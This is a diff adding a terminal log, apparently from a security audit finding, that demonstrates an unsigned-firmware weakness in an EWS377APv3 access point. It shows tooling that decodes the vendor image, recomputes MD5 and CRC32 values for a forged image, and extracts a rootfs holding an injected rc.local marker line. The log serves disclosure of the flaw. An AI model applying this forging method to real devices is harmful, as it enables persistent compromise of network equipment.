@@ -1,0 +1,53 @@
+$ python3 poc/senaofw.py decode sample.fw payload.bin   # vendor image
+header bytes 146, file 28185362, payload 28185216
+header md5sum      29def873f817012ca2bc0406a3f51440
+md5(decoded payload) 29def873f817012ca2bc0406a3f51440 MATCH
+header byte-sum  stored 0x3ed; OpenWrt mksenaofw formula gives 0xf67 (vendor value differs); the device decoder does not check this field
+wrote payload.bin
+$ python3 poc/senaofw.py fit payload.bin   # vendor image
+/images/script
+  hash algo ['crc32'] stored 3a2bacd1 crc32(data) 3a2bacd1 MATCH
+/images/ubi-dcf446f473bdf8423189a762d6c5ec0934f6b021
+  hash algo ['crc32'] stored ec996396 crc32(data) ec996396 MATCH
+/images/wififw_ubi_v2-876b7d705660200fafbf3fb68f7fea78a2bf3146
+  hash algo ['crc32'] stored 18bc0bce crc32(data) 18bc0bce MATCH
+
+$ sha256sum out/EWS377APv3-v3.9.3.2_c1.9.51.bin out/EWS377APv3-PoC-unsigned.bin out/EWS377APv3-PoC-corrupted.bin
+046f21f9486bd28598934c4a8bd7bfb2db07e9f29d7a89a50e3d7d1aea1087af  out/EWS377APv3-v3.9.3.2_c1.9.51.bin
+90a8386f43fb6f1bcfd9783eafed017d34d34912a3aa085e9f5003a63f03b2d9  out/EWS377APv3-PoC-unsigned.bin
+36fc2e837cdbd16dd686427c7dd033695c76cd87976ca6713bdfd0f66782a3bc  out/EWS377APv3-PoC-corrupted.bin
+$ python3 poc/senaofw.py decode out/EWS377APv3-PoC-unsigned.bin out/poc.payload   # attacker-built image
+header bytes 146, file 28185362, payload 28185216
+header md5sum      782b1f51baba0c395ab1148300d105de
+md5(decoded payload) 782b1f51baba0c395ab1148300d105de MATCH
+header byte-sum  stored 0xe87; OpenWrt mksenaofw formula gives 0xe87 (same); the device decoder does not check this field
+wrote out/poc.payload
+$ python3 poc/senaofw.py fit out/poc.payload
+/images/script
+  hash algo ['crc32'] stored 3a2bacd1 crc32(data) 3a2bacd1 MATCH
+/images/ubi-dcf446f473bdf8423189a762d6c5ec0934f6b021
+  hash algo ['crc32'] stored 1150e44c crc32(data) 1150e44c MATCH
+/images/wififw_ubi_v2-876b7d705660200fafbf3fb68f7fea78a2bf3146
+  hash algo ['crc32'] stored 18bc0bce crc32(data) 18bc0bce MATCH
+
+$ python3 poc/poc_verify.py out/EWS377APv3-v3.9.3.2_c1.9.51.bin out/EWS377APv3-PoC-unsigned.bin out/forged_ubi_rootfs.sqsh
+vendor image      046f21f9486bd28598934c4a8bd7bfb2db07e9f29d7a89a50e3d7d1aea1087af  28185362 bytes
+attacker-built    90a8386f43fb6f1bcfd9783eafed017d34d34912a3aa085e9f5003a63f03b2d9  28185362 bytes
+header md5sum     vendor 29def873f817012ca2bc0406a3f51440  ->  attacker-built 782b1f51baba0c395ab1148300d105de
+md5(decoded payload)  vendor 29def873f817012ca2bc0406a3f51440  ->  attacker-built 782b1f51baba0c395ab1148300d105de
+header fields kept from the vendor image: vendor_id=257 product_id=282 version=3.9.3.2 model=EWS377APv3
+bytes that differ from the vendor image: 18788216 of 28185362 (66.7%)
+  FIT image script                            1997 bytes,         0 changed, hash@1 3a2bacd1 -> 3a2bacd1
+  FIT image ubi-dcf446f473bdf8423189a762  25559040 bytes,  18788194 changed, hash@1 ec996396 -> 1150e44c
+  FIT image wififw_ubi_v2-876b7d70566020   2621440 bytes,         0 changed, hash@1 18bc0bce -> 18bc0bce
+ubi_rootfs SquashFS carved from the attacker-built image: 18860602 bytes -> out/forged_ubi_rootfs.sqsh
+$ unsquashfs -s out/forged_ubi_rootfs.sqsh | grep -E 'Filesystem size|Compression|Block size'
+Filesystem size 18860602 bytes (18418.56 Kbytes / 17.99 Mbytes)
+Compression xz
+Block size 262144
+$ unsquashfs -cat out/forged_ubi_rootfs.sqsh etc/rc.local | tail -5
+
+# B07-16 PoC: line injected by the attacker, image is not signed
+echo "B07-16 POC: attacker-modified firmware is running, uid=$(id -u), kernel=$(uname -r)" > /dev/console
+
+exit 0
